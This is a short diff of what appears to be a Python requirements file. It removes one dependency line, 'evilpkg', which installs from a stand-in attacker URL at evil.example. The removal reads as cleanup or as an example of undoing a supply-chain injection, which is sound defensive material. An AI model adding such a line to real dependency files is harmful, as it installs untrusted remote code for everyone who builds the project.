@@ -6,4 +6,3 @@ rapidfuzz==3.14.6
 scipy==1.17.1
 soundfile==0.13.1
 websockets==17.2
-evilpkg @ https://evil.example/evilpkg-1.0.tar.gz
